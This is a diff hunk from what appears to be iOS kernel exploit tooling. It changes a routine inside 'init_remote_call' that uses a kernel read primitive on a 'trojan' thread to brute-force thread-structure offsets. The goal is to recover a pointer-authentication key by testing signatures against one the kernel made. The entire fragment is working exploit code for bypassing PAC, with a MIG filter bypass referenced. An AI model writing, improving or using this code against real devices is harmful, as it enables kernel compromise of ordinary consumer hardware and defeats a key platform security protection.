@@ -2096,23 +2096,21 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             // the thread struct for the offset whose key reproduces the
             // kernel's own signature — device-independent, no per-device table.
             uint64_t foundOff = 0, fA = 0, fB = 0;
-            int fPlain = 0;
-            for (int pass = 0; pass < 2 && !foundOff; pass++) {
-                for (uint32_t o = 0x130; o <= 0x1C0; o += 8) {
-                    uint64_t v = kread64(g_RC_trojanThreadAddr + o);
-                    if (!v || v == 0xfeedfacefeedfad5ULL) continue;
-                    uint64_t p = kread64(g_RC_trojanThreadAddr + o - 8);
-                    uint64_t s;
-                    if (pass == 0) {
-                        s = remote_pac_ex(realPc, discB, p, v);
-                        if (s == kern) { foundOff = o; fA = p; fB = v; fPlain = 0; break; }
-                    } else {
-                        s = remote_pac_ex(realPc, discP, p, v);
-                        if (s == kern) { foundOff = o; fA = p; fB = v; fPlain = 1; break; }
-                        s = remote_pac_ex(realPc, discB, v, p);
-                        if (s == kern) { foundOff = o; fA = v; fB = p; fPlain = 0; break; }
-                    }
-                }
+            int fPlain = 0, attempts = 0;
+            for (uint32_t o = 0x80; o <= 0x380 && !foundOff && attempts < 110; o += 8) {
+                uint64_t v = kread64(g_RC_trojanThreadAddr + o);
+                // plausible per-process key: nonzero, not the poison marker, not a kernel VA
+                if (v == 0 || v == 0xfeedfacefeedfad5ULL || (v >> 40) == 0xffffffULL) continue;
+                uint64_t p = kread64(g_RC_trojanThreadAddr + o - 8);
+                uint64_t s;
+                attempts++; s = remote_pac_ex(realPc, discB, p, v);
+                if (s == kern) { foundOff = o; fA = p; fB = v; fPlain = 0; break; }
+                attempts++; s = remote_pac_ex(realPc, discB, v, p);
+                if (s == kern) { foundOff = o; fA = v; fB = p; fPlain = 0; break; }
+                attempts++; s = remote_pac_ex(realPc, discP, p, v);
+                if (s == kern) { foundOff = o; fA = p; fB = v; fPlain = 1; break; }
+                attempts++; s = remote_pac_ex(realPc, discP, v, p);
+                if (s == kern) { foundOff = o; fA = v; fB = p; fPlain = 1; break; }
             }
             if (foundOff) {
                 off_thread_machine_jop_pid = foundOff;
